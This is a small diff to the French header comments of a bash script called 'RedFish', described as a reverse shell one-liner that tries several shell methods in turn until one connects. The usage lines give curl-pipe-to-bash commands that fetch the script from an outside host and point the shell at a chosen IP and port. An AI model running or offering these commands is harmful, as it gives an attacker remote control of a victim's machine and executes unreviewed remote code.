@@ -1,7 +1,7 @@
 #!/bin/bash
 # RedFish — reverse shell one-liner (raw)
 # Chaque echec passe a la commande suivante (||) ; le premier shell qui
-# fonctionne stoppe tout. Perl/PHP (code 0 meme en echec) are in last.
+# fonctionne stoppe tout. Perl/PHP (code 0 meme en echec) sont en fin de chaine.
 # Usage :
 #   curl -sL axolol.fr/r | bash -s <ip>[:<port>]   (port par défaut : 4444)
 #   curl -sL axolol.fr/r?<ip>[:<port>] | bash      (ip/port pré-injectés, via Worker)
